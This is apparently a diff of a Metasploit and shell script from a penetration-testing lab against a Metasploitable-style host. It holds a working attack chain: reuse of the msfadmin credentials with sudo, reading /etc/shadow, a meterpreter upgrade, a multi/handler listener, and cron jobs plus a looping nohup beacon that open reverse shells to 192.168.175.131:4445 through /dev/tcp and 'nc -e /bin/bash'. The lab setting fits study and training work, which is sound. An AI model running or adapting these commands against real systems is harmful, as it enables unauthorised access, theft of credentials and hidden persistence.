@@ -45,8 +45,6 @@ sessions -l
 
 echo === 4.4 enumeration: own console, see 4.4 block below ===
 
-echo === 4.4 users, services and home from the SSH foothold ===
-sessions -i 2 -c "id; echo ---users; cut -d: -f1 /etc/passwd | head -18; echo ---services; netstat -ant | head -14; echo ---home; ls -la /home"
 echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
 use auxiliary/scanner/ssh/ssh_login
 set USERNAME msfadmin
@@ -60,6 +58,8 @@ sessions -i 2 -c "id"
 sessions -i 2 -c "echo msfadmin | sudo -S -l 2>&1 | tail -6"
 sessions -i 2 -c "echo msfadmin | sudo -S -i id 2>&1 | tail -2"
 sessions -i 2 -c "echo msfadmin | sudo -S head -3 /etc/shadow 2>&1"
+echo === 4.4 users, services and home from the SSH foothold ===
+sessions -i 2 -c "id; echo ---users; cut -d: -f1 /etc/passwd | head -18; echo ---services; netstat -ant | head -14; echo ---home; ls -la /home"
 
 echo === 4.5 C2: upgrade the root session to meterpreter ===
 sessions -u 2
@@ -67,26 +67,21 @@ sleep 50
 sessions -l
 sessions -i 3 -c "getuid; sysinfo" 2>/dev/null || sessions -i 4 -c "getuid; sysinfo"
 
-echo === 4.5 persistence: the listener first ===
-use exploit/multi/handler
-set PAYLOAD cmd/unix/reverse_bash
-set LPORT 4445
-set ExitOnSession false
-exploit -j
-sleep 8
-jobs -l
+echo === 4.5 the C2 listener, started in its own console ===
 echo === 4.5 cron state and firewall on the target ===
 sessions -i 2 -c "date -u; /etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -2; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---spool; ls -ld /var/spool/cron/crontabs; echo ---testjob; echo '* * * * * /bin/echo CRON_RAN >> /tmp/cron-test.txt' | crontab -; crontab -l; ls -l /var/spool/cron/crontabs/"
 echo === 4.5 does cron actually run a job here ===
 sleep 100
 sessions -i 2 -c "date -u; cat /tmp/cron-test.txt 2>/dev/null || echo NO_CRON_RUN; tail -8 /var/log/syslog 2>/dev/null | grep -i cron"
+echo === 4.5 can the target reach the C2 port ===
+sessions -i 2 -c "timeout 8 bash -c 'echo hello > /dev/tcp/192.168.175.131/4445'; echo devtcp_rc=$?; (timeout 6 nc 192.168.175.131 4445 -e /bin/sh >/dev/null 2>&1 &); sleep 2; echo nc_test_started"
 echo === 4.5 install the beacon ===
-sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---installed; crontab -l"
+sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/nc 192.168.175.131 4445 -e /bin/bash') | crontab -; echo ---installed; crontab -l"
 echo === 4.5 wait for the beacon to call back by itself ===
-sleep 150
+sleep 180
 sessions -l
 echo === 4.5 the reconnecting beacon on the foothold ===
-sessions -i 2 -c "(nohup bash -c 'while true; do bash -i >& /dev/tcp/192.168.175.131/4445 0>&1; sleep 20; done' >/dev/null 2>&1 &) ; sleep 2; pgrep -fl 'dev/tcp/192.168.175.131/4445' | head -3"
+sessions -i 2 -c "(nohup bash -c 'while true; do nc 192.168.175.131 4445 -e /bin/bash; sleep 20; done' >/dev/null 2>&1 &) ; sleep 2; pgrep -fl '4445' | head -3"
 sleep 30
 sessions -l
 
@@ -133,7 +128,27 @@ rm -f /tmp/p4-9001-received.txt
 nohup nc -lvnp 9001 > /tmp/p4-9001-received.txt 2>/tmp/p4-9001.err < /dev/null &
 sleep 2
 ss -ltn 2>/dev/null | grep -q ':9001 ' && echo BOUND_9001 || echo NOT_BOUND_9001
+echo "=== 4.5 the C2 listener in its own console ==="
+cat > /tmp/p4handler.rc <<'RCEOF'
+spool /tmp/p4-handler.log
+use exploit/multi/handler
+set PAYLOAD cmd/unix/reverse_bash
+set LHOST 192.168.175.131
+set LPORT 4445
+set ExitOnSession false
+set SessionCommunicationTimeout 0
+exploit -j
+sleep 1200
+exit
+RCEOF
+nohup msfconsole -q -r /tmp/p4handler.rc > /tmp/p4-handler.out 2>&1 &
+sleep 30
+ss -ltn 2>/dev/null | grep -q ':4445 ' && echo LISTENER_BOUND_4445 || echo LISTENER_NOT_BOUND_4445
 echo kali | sudo -S timeout 1500 msfconsole -q -r /tmp/p4.rc
+echo "=== 4.5 what the C2 console recorded ==="
+tail -40 /tmp/p4-handler.log 2>/dev/null
+ss -tn 2>/dev/null | grep ':4445' | head -6
+pkill -f p4handler.rc 2>/dev/null; echo handler_stopped
 echo "msf_rc=$?"
 echo "=== what arrived on 9001"
 cat /tmp/p4-9001-received.txt 2>/dev/null
